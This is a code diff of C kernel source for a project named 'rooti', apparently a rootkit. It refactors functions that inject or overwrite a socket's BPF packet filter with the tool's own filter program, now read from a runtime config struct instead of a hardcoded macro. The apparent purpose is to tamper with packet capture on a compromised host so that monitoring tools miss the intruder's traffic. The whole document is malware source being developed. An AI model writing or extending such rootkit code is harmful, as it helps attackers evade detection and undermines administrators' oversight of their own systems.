@@ -4,7 +4,7 @@
 #include "../../utils.h"
 #include "../../config.h"
 
-#ifdef ROOTI_PCAP_FILTER_METHOD_PROG
+#ifdef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
 
 static void rooti_replace_ret_instructions(struct sock_fprog_kern *fprog, loff_t program_offset)
 {
@@ -97,10 +97,7 @@ error_create_prog:
 
 int rooti_inject_packet_filter(struct sock *sock, struct sock_fprog __user *user_fprog)
 {
-    struct sock_fprog_kern rooti_fprog = {
-        .filter = ROOTI_PCAP_BPF_PROG,
-        .len = ROOTI_PCAP_BPF_PROG_COUNT
-    };
+    struct sock_fprog_kern rooti_fprog = rooti_config.pcap_fprog;
     struct sock_fprog_kern user_fprog_kernel;
     struct sock_fprog_kern merged_fprog;
     int err;
@@ -135,10 +132,7 @@ out_copy_fprog:
 
 int rooti_overwrite_packet_filter(struct sock *sock)
 {
-    struct sock_fprog_kern fprog = {
-        .filter = ROOTI_PCAP_BPF_PROG,
-        .len = ROOTI_PCAP_BPF_PROG_COUNT
-    };
+    struct sock_fprog_kern fprog = rooti_config.pcap_fprog;
 
     int err = rooti_attach_packet_filter(sock, &fprog);
     if (err) {
